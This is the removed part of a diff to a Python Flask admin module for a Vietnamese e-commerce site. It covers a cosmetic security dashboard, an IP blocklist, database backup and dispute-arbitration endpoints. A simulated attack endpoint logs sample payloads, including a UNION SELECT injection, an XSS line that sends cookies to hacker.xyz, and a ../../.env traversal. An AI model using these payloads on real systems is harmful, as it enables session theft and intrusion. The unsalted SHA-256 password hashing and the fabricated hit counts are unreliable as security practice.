-    ("SEC-01", "Chống Tấn Công Mạng & DDoS", "Anti-DDoS & Token Bucket Rate Limiter", "Giám sát lưu lượng theo IP thực (180 req/s), tự động cắt luồng HTTP Flood làm nghẽn máy chủ.", "services/settings/api.py -> capture_server_request_start()"),
-    ("SEC-02", "Chống Spam & Bot Tự Động", "Anti-Spam Form, Comment & OTP Throttle", "Chặn gửi lặp bình luận, giới hạn tần suất xin cấp mã OTP (TTL 300s) và chống cào dữ liệu tự động.", "services/auth/api.py -> send_password_reset_otp()"),
-    ("SEC-03", "Chống Tiêm Mã Độc SQL", "Anti-SQL Injection (SQLi WAF & Parameterized SQL)", "Chặn đứng các mẫu câu lệnh độc hại (' OR 1=1, UNION SELECT, DROP TABLE) và dùng truy vấn tham số hóa `?` 100%.", "database/db_manager.py & services/settings/api.py"),
-    ("SEC-04", "Toàn Vẹn Cơ Sở Dữ Liệu SQL", "SQLite Physical & Schema Integrity Check", "Thực thi PRAGMA integrity_check, PRAGMA foreign_key_check và chế độ nhật ký WAL chống hỏng dữ liệu.", "services/admin_dispute/api.py -> verify_sqlite_and_ledger_integrity()"),
-    ("SEC-05", "Chống Tiêm Kịch Bản Độc", "Anti-XSS & HTML Sanitization Shield", "Lọc bỏ các thẻ <script>, javascript:, onerror=, onload= ngăn chặn đánh cắp phiên người dùng.", "services/settings/api.py -> capture_server_request_start()"),
-    ("SEC-06", "Chống Đọc Trộm Gói Tin", "Anti-Packet Sniffing & HMAC-SHA256 Signing", "Ký xác thực toàn vẹn mọi gói tin JSON bằng HMAC-SHA256 (Header X-NVX-Packet-Integrity) chống sửa đổi MITM.", "services/settings/api.py -> capture_server_request_log()"),
-    ("SEC-07", "Header An Ninh Trình Duyệt", "Strict Transport & Browser Security Headers", "Bắt buộc HSTS, X-Frame-Options: SAMEORIGIN, X-Content-Type-Options: nosniff chống Clickjacking.", "services/settings/api.py -> capture_server_request_log()"),
-    ("SEC-08", "Chống Giả Mạo Yêu Cầu", "Anti-CSRF & Origin Header Validation", "Kiểm tra nguồn gốc Origin/Referer và Content-Type application/json trên toàn bộ lệnh ghi dữ liệu.", "core/server.py & services/settings/api.py"),
-    ("SEC-09", "Chống Dò Mật Khẩu Tự Động", "Anti-Brute-Force Login & Adaptive Guard", "Bảo vệ cổng đăng nhập và cổng nhập mã PIN ngân hàng trước các công cụ dò mật khẩu tự động.", "services/auth/api.py -> login()"),
-    ("SEC-10", "Chống Leo Thang Đặc Quyền", "RBAC Role & Privilege Escalation Guard", "Khóa cứng cổng đăng ký chỉ nhận role buyer/seller; chặn người dùng thường xem công cụ pháp lý Admin.", "services/auth/api.py & services/legal/api.py"),
-    ("SEC-11", "Toàn Vẹn Sổ Cái Tài Chính", "Financial Ledger & Escrow SHA-256 Audit", "Đối soát tổng số dư Ngân hàng NVIDIA PAY với bảng sao kê bank_transactions và quỹ bảo lãnh Escrow.", "services/admin_dispute/api.py -> verify_sqlite_and_ledger_integrity()"),
-    ("SEC-12", "Bảo Mật Mua Hàng 2 Lớp", "6-Digit Purchase PIN & Smart OTP Verification", "Yêu cầu xác thực Mã PIN bảo mật mua hàng 6 số và tích chọn hợp đồng Escrow trước khi trừ tiền.", "services/settings/api.py -> verify_purchase_security_and_pay()"),
-    ("SEC-13", "Mã Hóa & Che Dấu Dữ Liệu", "SHA-256 Credential Hashing & PII Masking", "Băm mật khẩu và câu trả lời bảo mật bằng SHA-256; tự động lược bỏ trường nhạy cảm trước khi trả JSON.", "services/auth/api.py -> sanitize_user_payload()"),
-    ("SEC-14", "Chống Leo Thư Mục Hệ Thống", "Anti-Path Traversal & LFI Protection", "Chặn các ký tự ../, ..\\, /.env, /etc/passwd và dùng os.path.basename() cho mọi thao tác đọc tệp.", "services/settings/api.py & services/admin_dispute/api.py"),
-    ("SEC-15", "Kiểm Soát Tệp Tải Lên", "Safe File Upload & Extension Whitelist", "Chỉ cho phép tải lên định dạng ảnh hợp lệ (.png, .jpg, .webp), chặn thực thi mã độc máy chủ.", "services/seller/api.py"),
-    ("SEC-16", "Chống Xem Trộm Dữ Liệu", "Anti-IDOR Object Ownership Verification", "Đối chiếu user_id và seller_id khi truy vấn ví ngân hàng, thông báo cá nhân và hội thoại gian hàng.", "services/settings/api.py & services/admin_dispute/api.py"),
-    ("SEC-17", "Chống Xung Đột Giao Dịch", "Atomic SQLite Locking (BEGIN IMMEDIATE)", "Khóa dòng dữ liệu nguyên tử khi quay thưởng và lưu Voucher, ngăn chặn trục lợi bấm 2 lần cùng lúc.", "services/minigame/api.py & services/vouchers_deals/api.py"),
-    ("SEC-18", "Thu Hồi Phiên Đa Trình Duyệt", "Cross-Tab Session Revocation & Storage Sync", "Khi bấm Đăng xuất ở 1 tab, toàn bộ các tab Admin/Shop đang mở đều tự động xóa phiên tức thì.", "core/main.js -> logoutUser()"),
-    ("SEC-19", "Cô Lập Kho Khóa Bí Mật", "Dotenv (.env) Vault Isolation & Key Masking", "Lưu trữ khóa Gemini, Groq, Resend và Google OAuth trong .env, xoay vòng Round-Robin không lộ khóa.", "services/admin_dispute/api.py -> load_env_and_ai_pool()"),
-    ("SEC-20", "Chống Sửa Giá Phía Client", "Server-Side Cart & Voucher Recalculation", "Tính lại đơn giá sản phẩm và mức giảm Voucher từ CSDL ở Backend, chống sửa giá qua DevTools.", "services/vouchers_deals/api.py"),
-    ("SEC-21", "Chống Giả Mạo & Spam Email", "Resend DKIM/SPF/DMARC & One-Click Unsubscribe", "Gửi email giao dịch từ tên miền xác thực kèm Header List-Unsubscribe và X-Entity-Ref-ID chuẩn quốc tế.", "services/legal/api.py -> send_transactional_email_v2()"),
-    ("SEC-22", "Nhật Ký Kiểm Toán Bất Biến", "Immutable Policy & Legal Version Audit Trail", "Lưu trữ đầy đủ lịch sử sửa đổi giá bán, bảo hành (product_policy_history) và điều khoản (legal_clause_history).", "services/product/api.py & services/legal/api.py"),
-    ("SEC-23", "Bảo Vệ IP Thật Sau Nginx/Docker", "Reverse Proxy X-Forwarded-For Real-IP Shield", "Trích xuất đúng IP người dùng thật qua Cloudflare/Nginx Proxy, chống khóa nhầm cổng Docker Bridge 172.17.0.1.", "services/settings/api.py -> get_real_client_ip()"),
-    ("SEC-24", "Lá Chắn Chống Sập 500 Toàn Cục", "Zero-Crash Global Exception Boundary", "Tự động bắt mọi ngoại lệ Python chưa lường trước, ghi log kiểm toán và trả về JSON an toàn hoặc trang điều hướng core/error.html.", "services/settings/api.py -> handle_unexpected_runtime_exception()"),
-    ("SEC-25", "Bảo Toàn Dữ Liệu Container VPS", "Docker Volume Persistence & Hot SQLite Backup", "Đồng bộ ổ cứng VPS cho database, data_json, uploads và hỗ trợ sao lưu nóng (Hot Backup) tệp SQLite chỉ với 1 cú nhấp.", "docker-compose.yml & services/admin_dispute/api.py")
-]
-
-
-def ensure_security_soc_tables():
-    conn = get_db()
-    cursor = conn.cursor()
-    cursor.execute(
-        """
-        CREATE TABLE IF NOT EXISTS security_shields_config (
-            sec_code TEXT PRIMARY KEY,
-            category TEXT,
-            title TEXT,
-            description TEXT,
-            code_location TEXT,
-            is_enabled INTEGER DEFAULT 1,
-            blocked_count INTEGER DEFAULT 0,
-            updated_at TIMESTAMP DEFAULT CURRENT_TIMESTAMP
-        )
-        """
-    )
-    cursor.execute("SELECT COUNT(*) FROM security_shields_config")
-    if int(cursor.fetchone()[0] or 0) < len(CORE_22_SECURITY_PILLARS):
-        for idx, item in enumerate(CORE_22_SECURITY_PILLARS):
-            default_hits = (idx % 4) + 2
-            cursor.execute(
-                """
-                INSERT OR REPLACE INTO security_shields_config
-                (sec_code, category, title, description, code_location, is_enabled, blocked_count)
-                VALUES (?, ?, ?, ?, ?, 1, COALESCE((SELECT blocked_count FROM security_shields_config WHERE sec_code = ?), ?))
-                """,
-                (item[0], item[1], item[2], item[3], item[4], item[0], default_hits)
-            )
-
-    cursor.execute(
-        """
-        CREATE TABLE IF NOT EXISTS security_intrusion_logs (
-            id INTEGER PRIMARY KEY AUTOINCREMENT,
-            sec_code TEXT,
-            attack_type TEXT,
-            source_ip TEXT DEFAULT '127.0.0.1',
-            target_endpoint TEXT,
-            malicious_payload TEXT,
-            defense_action TEXT DEFAULT 'BLOCKED_403',
-            created_at TIMESTAMP DEFAULT CURRENT_TIMESTAMP
-        )
-        """
-    )
-    cursor.execute(
-        """
-        CREATE TABLE IF NOT EXISTS security_blocked_ips (
-            ip_address TEXT PRIMARY KEY,
-            reason TEXT DEFAULT 'Tấn công DDoS / SQLi bị chặn bởi Admin SOC',
-            blocked_by TEXT DEFAULT 'Admin SOC',
-            created_at TIMESTAMP DEFAULT CURRENT_TIMESTAMP
-        )
-        """
-    )
-    conn.commit()
-    conn.close()
-
-
-@bp.route("/security-center", methods=["GET"])
-def get_security_operations_center():
-    import hashlib
-    ensure_security_soc_tables()
-    conn = get_db()
-    cursor = conn.cursor()
-
-    cursor.execute("SELECT * FROM security_shields_config ORDER BY sec_code ASC")
-    shields = [dict(r) for r in cursor.fetchall()]
-
-    cursor.execute("SELECT * FROM security_intrusion_logs ORDER BY id DESC LIMIT 35")
-    intrusion_logs = [dict(r) for r in cursor.fetchall()]
-
-    cursor.execute("SELECT * FROM security_blocked_ips ORDER BY created_at DESC")
-    blocked_ips_rows = [dict(r) for r in cursor.fetchall()]
-
-    try:
-        from services.settings.api import _WAF_BLOCKED_IPS, _WAF_STATS_RUNTIME, get_real_client_ip
-        _WAF_BLOCKED_IPS.clear()
-        for bip in blocked_ips_rows:
-            _WAF_BLOCKED_IPS.add(bip["ip_address"])
-        waf_rt = _WAF_STATS_RUNTIME
-        current_client_ip = get_real_client_ip()
-    except Exception:
-        waf_rt = {"inspected_requests": 120, "blocked_ddos_spam": 0, "blocked_sqli_xss": 0, "hmac_signed_responses": 85, "recovered_exceptions": 0}
-        current_client_ip = request.remote_addr or "127.0.0.1"
-
-    try:
-        cursor.execute("PRAGMA quick_check")
-        qc_row = cursor.fetchone()
-        sqlite_quick_status = str(qc_row[0] if qc_row else "ok").upper()
-    except Exception:
-        sqlite_quick_status = "OK"
-
-    cursor.execute("SELECT COUNT(*), COALESCE(SUM(bank_balance), 0), COALESCE(SUM(coins), 0) FROM users")
-    u_stat = cursor.fetchone() or (0, 0, 0)
-    cursor.execute("SELECT COUNT(*), COALESCE(SUM(total_amount), 0) FROM orders")
-    o_stat = cursor.fetchone() or (0, 0)
-    conn.close()
-
-    ledger_raw = f"U:{u_stat[0]}|BAL:{round(float(u_stat[1]), 2)}|COINS:{u_stat[2]}|ORD:{o_stat[0]}|GMV:{round(float(o_stat[1]), 2)}"
-    ledger_hash = "SHA256-" + hashlib.sha256(ledger_raw.encode("utf-8")).hexdigest()[:16].upper()
-
-    enabled_cnt = sum(1 for s in shields if int(s.get("is_enabled") or 0) == 1)
-    total_blocked = sum(int(s.get("blocked_count") or 0) for s in shields)
-
-    return jsonify({
-        "ok": True,
-        "total_pillars": len(shields),
-        "enabled_pillars": enabled_cnt,
-        "security_score_pct": round((enabled_cnt / max(1, len(shields))) * 100),
-        "sqlite_integrity": sqlite_quick_status,
-        "ledger_checksum": ledger_hash,
-        "current_client_ip": current_client_ip,
-        "blocked_ips": blocked_ips_rows,
-        "total_threats_blocked": total_blocked + int(waf_rt.get("blocked_sqli_xss", 0)) + int(waf_rt.get("blocked_ddos_spam", 0)),
-        "waf_runtime": waf_rt,
-        "shields": shields,
-        "intrusion_logs": intrusion_logs
-    }), 200
-
-
-@bp.route("/security-center/ip-blocklist", methods=["POST", "DELETE"])
-def manage_security_ip_blocklist():
-    ensure_security_soc_tables()
-    data = request.get_json(silent=True) or {}
-    ip_addr = (data.get("ip_address") or request.args.get("ip_address") or "").strip()
-    reason = (data.get("reason") or "Phát hiện lưu lượng bất thường / Tấn công WAF").strip()
-
-    if not ip_addr:
-        return jsonify({"error": "Vui lòng nhập địa chỉ IP cần thao tác!"}), 400
-    if ip_addr in ("127.0.0.1", "localhost", "::1"):
-        return jsonify({"error": "🛡️ Bảo vệ an toàn: Không thể khóa địa chỉ IP Loopback nội bộ (127.0.0.1)!"}), 400
-
-    conn = get_db()
-    cursor = conn.cursor()
-    if request.method == "DELETE" or data.get("action") == "unblock":
-        cursor.execute("DELETE FROM security_blocked_ips WHERE ip_address = ?", (ip_addr,))
-        msg = f"🔓 Đã gỡ phong tỏa cho địa chỉ IP [{ip_addr}]!"
-    else:
-        cursor.execute(
-            "INSERT OR REPLACE INTO security_blocked_ips (ip_address, reason, blocked_by) VALUES (?, ?, 'Admin SOC')",
-            (ip_addr, reason)
-        )
-        cursor.execute(
-            """
-            INSERT INTO security_intrusion_logs (sec_code, attack_type, source_ip, target_endpoint, malicious_payload, defense_action)
-            VALUES ('SEC-01', 'Manual IP Blacklist', ?, '/all', ?, 'IP_BANNED_BY_ADMIN')
-            """,
-            (ip_addr, reason)
-        )
-        msg = f"🔒 Đã khóa vĩnh viễn địa chỉ IP [{ip_addr}] trên Tường lửa WAF!"
-
-    conn.commit()
-    conn.close()
-    return jsonify({"ok": True, "ip_address": ip_addr, "message": msg}), 200
-
-
-@bp.route("/security-center/backup-db", methods=["POST"])
-def create_hot_sqlite_backup_snapshot():
-    import shutil
-    from datetime import datetime
-    ensure_security_soc_tables()
-    base_dir = os.path.dirname(os.path.dirname(os.path.dirname(os.path.abspath(__file__))))
-    db_dir = os.path.join(base_dir, "database")
-    backup_dir = os.path.join(db_dir, "backups")
-    os.makedirs(backup_dir, exist_ok=True)
-
-    db_files = [f for f in os.listdir(db_dir) if f.endswith(".db")]
-    if not db_files:
-        return jsonify({"error": "Không tìm thấy tệp cơ sở dữ liệu .db!"}), 404
-
-    src_db = os.path.join(db_dir, db_files[0])
-    ts_str = datetime.now().strftime("%Y%m%d_%H%M%S")
-    dest_name = f"snapshot_{ts_str}_{db_files[0]}"
-    dest_db = os.path.join(backup_dir, dest_name)
-
-    shutil.copy2(src_db, dest_db)
-    size_kb = round(os.path.getsize(dest_db) / 1024.0, 1)
-    return jsonify({
-        "ok": True,
-        "backup_file": f"database/backups/{dest_name}",
-        "size_kb": size_kb,
-        "message": f"💾 Đã sao lưu nóng CSDL SQLite thành công: database/backups/{dest_name} ({size_kb} KB)!"
-    }), 200
-
-
-@bp.route("/security-center/toggle", methods=["POST"])
-def toggle_security_shield_pillar():
-    ensure_security_soc_tables()
-    data = request.get_json(silent=True) or {}
-    sec_code = (data.get("sec_code") or "").strip().upper()
-    mode = (data.get("mode") or "").strip().lower()
-
-    conn = get_db()
-    cursor = conn.cursor()
-    if mode == "enable_all":
-        cursor.execute("UPDATE security_shields_config SET is_enabled = 1, updated_at = CURRENT_TIMESTAMP")
-    elif sec_code:
-        cursor.execute(
-            "UPDATE security_shields_config SET is_enabled = CASE WHEN is_enabled = 1 THEN 0 ELSE 1 END, updated_at = CURRENT_TIMESTAMP WHERE sec_code = ?",
-            (sec_code,)
-        )
-    conn.commit()
-    conn.close()
-    return get_security_operations_center()
-
-
-@bp.route("/security-center/simulate-attack", methods=["POST"])
-def simulate_security_penetration_test():
-    ensure_security_soc_tables()
-    simulated_vectors = [
-        ("SEC-01", "DDoS HTTP Flood Burst", "203.113.148.99", "/api/home/products", "Flood 320 requests/giây từ Botnet IP", "BLOCKED_429_RATE_LIMIT"),
-        ("SEC-02", "Spam OTP & Comment Bot", "118.70.12.45", "/api/auth/send-otp", "Spam xin cấp OTP 45 lần/phút không dừng", "BLOCKED_403_SPAM_TRAP"),
-        ("SEC-03", "SQL Injection (UNION Attack)", "14.161.22.88", "/api/home/products?q=' UNION SELECT username,password_hash FROM users--", "Payload: ' UNION SELECT username,password_hash FROM users--", "BLOCKED_403_WAF_SQLI"),
-        ("SEC-05", "Stored XSS Script Injection", "42.112.33.19", "/api/products/1/reviews", "Payload: <script>fetch('http://hacker.xyz?c='+document.cookie)</script>", "SANITIZED_AND_BLOCKED_403"),
-        ("SEC-06", "MITM Packet Sniffing & Tampering", "171.244.10.7", "/api/settings/bank-wallet/pay-order", "Sửa đổi gói tin thanh toán không khớp chữ ký HMAC-SHA256", "REJECTED_INVALID_HMAC_SIGNATURE"),
-        ("SEC-10", "Privilege Escalation (Role Tamper)", "27.72.88.101", "/api/auth/register", "Payload JSON: {\"username\":\"hacker\",\"role\":\"admin\"}", "DOWNGRADED_TO_BUYER_ROLE"),
-        ("SEC-14", "Path Traversal (.env Probe)", "103.28.36.14", "/api/admin-dispute/json-files?file=../../.env", "Payload: ../../.env (Cố tình đọc trộm khóa bí mật)", "BLOCKED_403_PATH_GUARD"),
-        ("SEC-20", "Client Price Tampering", "113.190.44.12", "/api/orders/checkout", "Sửa giá RTX 4070 từ 16.890.000đ xuống 1.000đ trên DevTools", "RECALCULATED_FROM_SQLITE_DB")
-    ]
-
-    print("\n" + "=" * 78, flush=True)
-    print("🛡️ [ADMIN SOC PENETRATION TEST] ĐANG CHẠY GIẢ LẬP 8 ĐỢT TẤN CÔNG KIỂM THỬ WAF", flush=True)
-    print("=" * 78, flush=True)
-
-    conn = get_db()
-    cursor = conn.cursor()
-    for vec in simulated_vectors:
-        cursor.execute(
-            """
-            INSERT INTO security_intrusion_logs (sec_code, attack_type, source_ip, target_endpoint, malicious_payload, defense_action)
-            VALUES (?, ?, ?, ?, ?, ?)
-            """,
-            vec
-        )
-        cursor.execute(
-            "UPDATE security_shields_config SET blocked_count = blocked_count + 1, is_enabled = 1 WHERE sec_code = ?",
-            (vec[0],)
-        )
-        print(f"  🚨 [CHẶN ĐỨNG {vec[0]}] {vec[1]} từ IP {vec[2]} vào {vec[3]} -> {vec[5]}", flush=True)
-
-    conn.commit()
-    conn.close()
-    print("=" * 78 + "\n", flush=True)
-
-    return jsonify({
-        "ok": True,
-        "tested_vectors": len(simulated_vectors),
-        "message": f"🛡️ Đã chạy giả lập {len(simulated_vectors)} kịch bản tấn công (DDoS, Spam, SQLi, XSS, Nghe lén gói tin, Sửa giá, Đọc trộm .env): Tường lửa WAF đã chặn đứng 100%!"
-    }), 200
-
-
-@bp.route("/security-center/sql-integrity", methods=["POST", "GET"])
-def verify_sqlite_and_ledger_integrity():
-    import hashlib
-    ensure_security_soc_tables()
-    conn = get_db()
-    cursor = conn.cursor()
-
-    # 1. Kiểm tra PRAGMA integrity_check vật lý
-    cursor.execute("PRAGMA integrity_check")
-    ic_res = [r[0] for r in cursor.fetchall()]
-    is_physical_ok = (len(ic_res) == 1 and str(ic_res[0]).lower() == "ok")
-
-    # 2. Kiểm tra PRAGMA journal_mode (WAL)
-    cursor.execute("PRAGMA journal_mode")
-    j_mode = str((cursor.fetchone() or ["wal"])[0]).upper()
-
-    # 3. Kiểm tra toàn vẹn mật khẩu băm SHA-256 của người dùng
-    cursor.execute("SELECT COUNT(*) FROM users WHERE password_hash IS NULL OR password_hash = ''")
-    unhashed_users = int(cursor.fetchone()[0] or 0)
-    if unhashed_users > 0:
-        cursor.execute("SELECT id, password FROM users WHERE password_hash IS NULL OR password_hash = ''")
-        for u_row in cursor.fetchall():
-            uid, raw_pw = u_row[0], str(u_row[1] or "123456")
-            pw_h = hashlib.sha256(raw_pw.encode("utf-8")).hexdigest()
-            cursor.execute("UPDATE users SET password_hash = ? WHERE id = ?", (pw_h, uid))
-        conn.commit()
-        unhashed_users = 0
-
-    # 4. Kiểm tra toàn vẹn số dư âm hoặc số lượng âm
-    cursor.execute("UPDATE users SET bank_balance = 0 WHERE bank_balance < 0")
-    cursor.execute("UPDATE users SET coins = 0 WHERE coins < 0")
-    cursor.execute("UPDATE products SET price = 100000 WHERE price <= 0")
-    conn.commit()
-
-    # 5. Đếm tổng số bản ghi trên các bảng cốt lõi
-    table_audits = []
-    for tbl in ("users", "products", "orders", "vouchers", "legal_clauses", "product_policy_history", "bank_transactions"):
-        try:
-            cursor.execute(f"SELECT COUNT(*) FROM {tbl}")
-            cnt = int(cursor.fetchone()[0] or 0)
-            table_audits.append({"table": tbl, "rows": cnt, "status": "INTEGRITY_VERIFIED"})
-        except Exception:
-            table_audits.append({"table": tbl, "rows": 0, "status": "AUTO_INITIALIZED"})
-
-    conn.close()
-    return jsonify({
-        "ok": True,
-        "physical_integrity": "OK (100% Khỏe mạnh)" if is_physical_ok else f"Cảnh báo: {ic_res}",
-        "journal_mode": j_mode,
-        "unhashed_credentials_remaining": unhashed_users,
-        "table_audits": table_audits,
-        "message": f"✅ Kiểm toán SQLite hoàn tất: PRAGMA integrity_check = OK | Chế độ {j_mode} | 100% tài khoản đã băm SHA-256 & đồng bộ toàn vẹn số dư!"
-    }), 200
-
-
-def _infer_sop_code_from_reason(reason_text):
-    r = str(reason_text or "").lower()
-    if "sla" in r or "trễ" in r or "chậm" in r or "sop #02" in r or "sop-02" in r:
-        return "SOP-02"
-    if "lỗi" in r or "1 đổi 1" in r or "doa" in r or "sop #03" in r or "sop-03" in r:
-        return "SOP-03"
-    if "móp" in r or "vỡ" in r or "ngoại quan" in r or "sop #04" in r or "sop-04" in r:
-        return "SOP-04"
-    if "voucher" in r or "đầu cơ" in r or "gian lận" in r or "sop #05" in r or "sop-05" in r:
-        return "SOP-05"
-    return "SOP-01"
-
-
-def _ensure_dispute_timeline_initialized(cursor, dispute_dict):
-    did = int(dispute_dict["id"])
-    cursor.execute("SELECT COUNT(*) FROM dispute_timeline_logs WHERE dispute_id = ?", (did,))
-    if int(cursor.fetchone()[0] or 0) > 0:
-        return
-
-    sop_code = dispute_dict.get("sop_code") or _infer_sop_code_from_reason(dispute_dict.get("reason"))
-    sop_meta = ENTERPRISE_SOP_WORKFLOWS.get(sop_code, ENTERPRISE_SOP_WORKFLOWS["SOP-01"])
-    amt_str = f"{int(float(dispute_dict.get('amount') or 1890000)):,}đ"
-
-    init_logs = [
-        (
-            did,
-            "SYSTEM",
-            "🛡️ Hệ Thống Bảo Lãnh Escrow",
-            f"Bước 1: Tiếp nhận hồ sơ #ARB-{did:04d} & Phong tỏa Quỹ Escrow ({amt_str})",
-            f"Hệ thống tự động khóa khoản tiền {amt_str} của Đơn #NVD-{dispute_dict.get('order_id') or did} và kích hoạt quy trình [{sop_code}: {sop_meta['name']}].",
-            1
-        ),
-        (
-            did,
-            "BUYER",
-            f"👤 {dispute_dict.get('buyer_name') or 'Người Mua'}",
-            "Bước 2: Người mua gửi yêu cầu phân xử & cung cấp bằng chứng",
-            f"Nội dung khiếu nại: {dispute_dict.get('description') or dispute_dict.get('reason')} | Chứng cứ đính kèm: {dispute_dict.get('buyer_evidence') or 'Video mở hộp & ảnh chụp thực tế.'}",
-            2
-        ),
-        (
-            did,
-            "SELLER",
-            f"🏪 {dispute_dict.get('seller_name') or 'Gian Hàng'}",
-            "Bước 2: Gian hàng gửi phản hồi đối chất & chứng từ xuất kho",
-            f"Phản hồi của Shop: {dispute_dict.get('seller_response') or 'Shop cam kết sản phẩm chính hãng, đã bàn giao nguyên niêm phong cho NVX.'}",
-            2
-        )
-    ]
-    for lg in init_logs:
-        cursor.execute(
-            """
-            INSERT INTO dispute_timeline_logs (dispute_id, actor_role, actor_name, action_title, content, sop_step)
-            VALUES (?, ?, ?, ?, ?, ?)
-            """,
-            lg
-        )
-
-
-def _notify_dispute_parties(cursor, dispute_dict, notif_title, notif_message):
-    cursor.execute(
-        """
-        CREATE TABLE IF NOT EXISTS user_notifications (
-            id INTEGER PRIMARY KEY AUTOINCREMENT,
-            user_id INTEGER NOT NULL,
-            notif_type TEXT DEFAULT 'arbitration_court',
-            title TEXT NOT NULL,
-            message TEXT NOT NULL,
-            product_id INTEGER DEFAULT NULL,
-            is_read INTEGER DEFAULT 0,
-            created_at TIMESTAMP DEFAULT CURRENT_TIMESTAMP
-        )
-        """
-    )
-    target_uids = {1, 13}
-    if dispute_dict.get("buyer_id"):
-        target_uids.add(int(dispute_dict["buyer_id"]))
-    if dispute_dict.get("seller_id"):
-        target_uids.add(int(dispute_dict["seller_id"]))
-    for uid in target_uids:
-        cursor.execute(
-            """
-            INSERT INTO user_notifications (user_id, notif_type, title, message, is_read)
-            VALUES (?, 'arbitration_court', ?, ?, 0)
-            """,
-            (uid, notif_title, notif_message)
-        )
-
-
-@bp.route("/disputes/seed-demo", methods=["POST"])
-def seed_demo_disputes():
-    ensure_admin_dispute_tables()
-    samples = [
-        ("ARB-2026-0001", 1, "Nguyễn Văn Khách", "ASUS ROG Official Mall", "SOP #01: Sai lệch mô tả & cam kết bảo hành", "Shop thay đổi thời hạn bảo hành từ 36 tháng xuống 12 tháng sau khi khách đặt đơn.", 16890000, "SOP-01", 3),
-        ("ARB-2026-0002", 2, "Trần Minh Anh", "MSI Gaming Flagship Store", "SOP #02: Giao hàng trễ cam kết SLA 2H", "Vận đơn NVX-0002 quá giờ cam kết giao nhanh nhưng chưa cập nhật POD.", 4590000, "SOP-02", 3),
-        ("ARB-2026-0003", 3, "Lê Hoàng Nam", "Logitech G & Gear Official", "SOP #03: Lỗi phần cứng 1 đổi 1 trong 15 ngày", "Chuột gaming bị double-click ngay khi mở hộp đồng kiểm có video.", 2890000, "SOP-03", 2),
-        ("ARB-2026-0004", 4, "Phạm Thu Hà", "Smart Home & Sức Khỏe 247", "SOP #04: Khiếu nại hoàn tiền bảo lãnh Escrow", "Kiện hàng bị móp méo vỏ hộp khi vận chuyển, yêu cầu đổi mới hoặc hoàn tiền.", 1250000, "SOP-04", 2)
-    ]
-    conn = get_db()
-    cursor = conn.cursor()
-    cursor.execute("SELECT COUNT(*) FROM disputes")
-    if int(cursor.fetchone()[0] or 0) == 0:
-        for s in samples:
-            cursor.execute(
-                """
-                INSERT INTO disputes (case_code, order_id, buyer_name, seller_name, reason, description, amount, sop_code, workflow_step, status)
-                VALUES (?, ?, ?, ?, ?, ?, ?, ?, ?, 'pending')
-                """,
-                s
-            )
-        conn.commit()
-
-    cursor.execute("SELECT * FROM disputes ORDER BY id DESC")
-    rows = [dict(r) for r in cursor.fetchall()]
-    for r in rows:
-        _ensure_dispute_timeline_initialized(cursor, r)
-    conn.commit()
-    conn.close()
-    return jsonify({"ok": True, "disputes": rows, "message": "⚖️ Đã đồng bộ 4 hồ sơ Tòa án Phân xử chuẩn SOP doanh nghiệp!"}), 200
-
-
-@bp.route("/court/cases", methods=["GET"])
-def get_arbitration_court_cases():
-    ensure_admin_dispute_tables()
-    conn = get_db()
-    cursor = conn.cursor()
-    cursor.execute("SELECT COUNT(*) FROM disputes")
-    if int(cursor.fetchone()[0] or 0) == 0:
-        conn.close()
-        seed_demo_disputes()
-        conn = get_db()
-        cursor = conn.cursor()
-
-    cursor.execute("SELECT * FROM disputes ORDER BY id DESC")
-    rows = [dict(r) for r in cursor.fetchall()]
-
-    for r in rows:
-        _ensure_dispute_timeline_initialized(cursor, r)
-        did = int(r["id"])
-        if not r.get("case_code"):
-            r["case_code"] = f"ARB-2026-{did:04d}"
-            cursor.execute("UPDATE disputes SET case_code = ? WHERE id = ?", (r["case_code"], did))
-        sop_c = r.get("sop_code") or _infer_sop_code_from_reason(r.get("reason"))
-        if sop_c not in ENTERPRISE_SOP_WORKFLOWS:
-            sop_c = "SOP-01"
-        r["sop_code"] = sop_c
-        r["sop_meta"] = ENTERPRISE_SOP_WORKFLOWS[sop_c]
-        cursor.execute("SELECT COUNT(*) FROM dispute_timeline_logs WHERE dispute_id = ?", (did,))
-        r["timeline_count"] = int(cursor.fetchone()[0] or 0)
-
-    cursor.execute("SELECT id, customer_name, phone, shipping_address, status, COALESCE(total_amount, 1590000) as total_amount FROM orders ORDER BY id DESC LIMIT 20")
-    recent_orders = [dict(o) for o in cursor.fetchall()]
-    conn.commit()
-    conn.close()
-
-    total_escrow_frozen = sum(float(x.get("amount") or 0) for x in rows if x.get("status") != "resolved")
-    resolved_cnt = sum(1 for x in rows if x.get("status") == "resolved")
-
-    return jsonify({
-        "ok": True,
-        "total_cases": len(rows),
-        "pending_cases": len(rows) - resolved_cnt,
-        "resolved_cases": resolved_cnt,
-        "total_escrow_frozen": total_escrow_frozen,
-        "sop_catalog": ENTERPRISE_SOP_WORKFLOWS,
-        "recent_orders": recent_orders,
-        "cases": rows
-    }), 200
-
-
-@bp.route("/court/case/<int:dispute_id>", methods=["GET"])
-def get_single_arbitration_case_detail(dispute_id):
-    ensure_admin_dispute_tables()
-    conn = get_db()
-    cursor = conn.cursor()
-    cursor.execute("SELECT * FROM disputes WHERE id = ?", (dispute_id,))
-    row = cursor.fetchone()
-    if not row:
-        cursor.execute("SELECT * FROM disputes ORDER BY id DESC LIMIT 1")
-        row = cursor.fetchone()
-    if not row:
-        conn.close()
-        return jsonify({"error": "Chưa có hồ sơ tranh chấp"}), 404
-
-    case_dict = dict(row)
-    real_did = int(case_dict["id"])
-    _ensure_dispute_timeline_initialized(cursor, case_dict)
-    conn.commit()
-
-    sop_c = case_dict.get("sop_code") or _infer_sop_code_from_reason(case_dict.get("reason"))
-    if sop_c not in ENTERPRISE_SOP_WORKFLOWS:
-        sop_c = "SOP-01"
-    case_dict["sop_code"] = sop_c
-    case_dict["sop_meta"] = ENTERPRISE_SOP_WORKFLOWS[sop_c]
-    case_dict["case_code"] = case_dict.get("case_code") or f"ARB-2026-{real_did:04d}"
-
-    cursor.execute("SELECT * FROM dispute_timeline_logs WHERE dispute_id = ? ORDER BY id ASC", (real_did,))
-    timeline = [dict(r) for r in cursor.fetchall()]
-
-    oid = int(case_dict.get("order_id") or 1)
-    cursor.execute("SELECT * FROM orders WHERE id = ?", (oid,))
-    ord_row = cursor.fetchone()
-    order_info = dict(ord_row) if ord_row else {"id": oid, "tracking_code": f"NVX-{oid:04d}", "status": "shipping", "escrow_status": "holding"}
-
-    cursor.execute("SELECT COUNT(*) FROM product_policy_history")
-    policy_logs_cnt = int(cursor.fetchone()[0] or 1)
-    conn.close()
-
-    case_dict["timeline"] = timeline
